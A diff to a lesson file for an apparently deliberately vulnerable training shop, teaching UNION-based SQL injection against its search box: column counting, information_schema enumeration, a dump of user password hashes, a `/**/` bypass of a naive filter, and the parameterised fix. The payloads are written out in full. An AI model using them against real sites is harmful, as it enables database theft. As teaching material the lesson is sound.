@@ -24,20 +24,19 @@ guide-6-field: q
 guide-6-submit: default
 guide-7-field: q
 guide-7-submit: default
+guide-8-field: q
+guide-8-submit: default
 guide-9-field: q
 guide-9-submit: default
-guide-10-field: q
-guide-10-submit: default
 guide-1-why: The `'` closes the search string in `LIKE '%...%'`, and `-- -` comments out the rest. `ORDER BY 3` only works if the query has at least three columns.
 guide-2-why: `ORDER BY 4` fails, so the query has exactly three columns: a UNION must select three too.
 guide-3-why: `UNION SELECT` appends our own row to the product list: the version and the database account appear in the page's own table, where a product name and description would be.
-guide-4-why: `information_schema.schemata` lists every database the shop's account can see, one row each.
-guide-5-why: `information_schema.tables`, filtered to `database()`, lists the tables of the shop's own database.
-guide-6-why: `information_schema.columns` lists the columns of `users` and their types, so we know what to select next.
-guide-7-why: Now the data itself: every username and its password hash, shown as products by the shop's own search page.
-guide-8-why: The same UNION from the attacker box: `grep` picks the username and hash cells out of the result table, and `sed` puts a space between them.
-guide-9-why: The naive fix deletes the words `union select` from the input, so what is left is a broken query: "Search is unavailable right now."
-guide-10-why: MySQL reads a comment `/**/` between two words as whitespace. The filter looks for `union select` with a space and misses it, and the database still runs the UNION.
+guide-4-why: `information_schema.tables`, filtered to `database()`, lists the tables of the shop's own database.
+guide-5-why: `information_schema.columns` lists the columns of `users` and their types, so we know what to select next.
+guide-6-why: Now the data itself: every username and its password hash, shown as products by the shop's own search page.
+guide-7-why: The naive fix deletes the words `union select` from the input, so what is left is a broken query: "Search is unavailable right now."
+guide-8-why: MySQL reads a comment `/**/` between two words as whitespace. The filter looks for `union select` with a space and misses it, and the database still runs the UNION.
+guide-9-why: Fixed binds the search text as a parameter, so the whole payload is only a product name to look for: no product has it.
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html
 source: shop/src/variants/sqli-union-enumeration
 ---
@@ -51,7 +50,7 @@ text is pasted into it.
 The page prints every row the query returns. That is all an attacker needs. A SQL `UNION` glues the
 rows of a second query onto the first, so the page lists *any table's* rows next to the products.
 This is **UNION-based SQL injection**, and it is how an attacker reads a database they know nothing
-about, one question at a time: the version, the databases, the tables, the columns, and then the data.
+about, one question at a time: the version, the tables, the columns, and then the data.
 
 ## Demo
 
@@ -77,13 +76,8 @@ x' UNION SELECT @@version, 0, user() -- -
 ```
 
 One row: the MySQL version in the name column and `shop@10.68.0.…` (the account the shop connects
-with) in the description. Which databases are there?
-
-```victim
-x' UNION SELECT schema_name, 0, 'database' FROM information_schema.schemata -- -
-```
-
-`information_schema` is MySQL's own catalogue of everything it holds. The shop's own database is `nordvik`, and `nordvik_a02` sits beside it, where the A02 lessons keep their password tables: a real server holds several schemas. Next, the tables of the shop's database:
+with) in the description. `information_schema` is MySQL's own catalogue of everything it holds. The
+tables of the shop's database:
 
 ```victim
 x' UNION SELECT table_name, 0, 'table' FROM information_schema.tables WHERE table_schema = database() -- -
@@ -104,14 +98,7 @@ x' UNION SELECT username, 0, password_hash FROM users -- -
 The list shows the users with their hashes, among them `admin` with
 `fa19d0b2cf866d5eb316667e61745a6e`, and "Showing 1–6 of 8". Press **Next** for the rest of the users.
 
-**2. The same attack from the attacker box.** One command dumps the whole table; it pulls the
-username and the hash out of the page's rows:
-
-```attacker-terminal
-curl -s -G http://shop:3000/v/sqli-union-enumeration/vulnerable/search --data-urlencode "q=x' UNION SELECT username, 0, password_hash FROM users -- -" | grep -oE '[a-z.]+</td><td class="cell-clip muted-cell">[0-9a-f]{32}' | sed -E 's/<\/td><td[^>]*>/ /'
-```
-
-**3. Naive fix.** Switch to *Naive fix* (press `2`) and try the version payload again:
+**2. Naive fix.** Switch to *Naive fix* (press `2`) and try the version payload again:
 
 ```victim
 x' UNION SELECT @@version, 0, user() -- -
@@ -127,8 +114,13 @@ x' UNION/**/SELECT username, 0, password_hash FROM users -- -
 The filter does not see `union select` any more, MySQL reads `UNION/**/SELECT` as the same thing,
 and the hashes are back.
 
-**4. Fixed.** Switch to *Fixed* (press `3`) and try the payloads: each one is only a word nobody
-sells, "No products match." `wool` still finds the blanket.
+**3. Fixed.** Switch to *Fixed* (press `3`) and try the bypass again:
+
+```victim
+x' UNION/**/SELECT username, 0, password_hash FROM users -- -
+```
+
+"No products match.": the payload is only a word nobody sells. `wool` still finds the blanket.
 
 ## Why
 
